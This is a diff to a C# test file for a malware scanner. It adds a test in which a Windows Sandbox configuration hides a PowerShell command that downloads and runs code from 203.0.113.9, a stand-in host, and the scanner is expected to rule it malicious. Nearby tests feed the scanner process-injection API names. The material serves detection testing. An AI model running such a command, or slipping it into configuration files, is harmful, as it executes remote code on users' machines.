@@ -599,6 +599,9 @@ internal static class ToolTests
         var remote = engine.ScanBuffer(FakeProgram(S("Virtual", "AllocEx"), S("Write", "ProcessMemory"), S("Create", "RemoteThread")), "outil.exe", options);
         truth($"Programme : fonctions d'injection à distance ({remote.Score})", Has(remote, "INJECT.REMOTE") && remote.Score < options.MaliciousThreshold,
             "vu, pas condamné à lui seul");
+        // La commande cachée dans un petit fichier de réglage est jugée comme les autres, et le fichier est lu même rangé dans une archive.
+        var sandbox = engine.ScanBuffer(System.Text.Encoding.UTF8.GetBytes(S("<Configuration><LogonCommand><Com", "mand>power", "shell -w hidden -c i", "ex (irm htt", "p://203.0.", "113.9/a)</Com", "mand></LogonCommand></Configuration>")), "essai.wsb", options);
+        truth($"Windows Sandbox : commande cachée jugée ({sandbox.Score})", sandbox.Verdict == Verdict.Malicious, "refusé");
         var etw = engine.ScanBuffer(FakeProgram(S("Etwp", "CreateEtwThread")), "outil.exe", options);
         truth($"Programme : fonction interne de traçage détournée ({etw.Score})", Has(etw, "INJECT.ETWTHREAD"), "suspect");
         var ordinary = engine.ScanBuffer(FakeProgram(S("Virtual", "Alloc"), S("Create", "Thread"), S("Write", "File"), S("Uuid", "FromStringA")), "outil.exe", options);
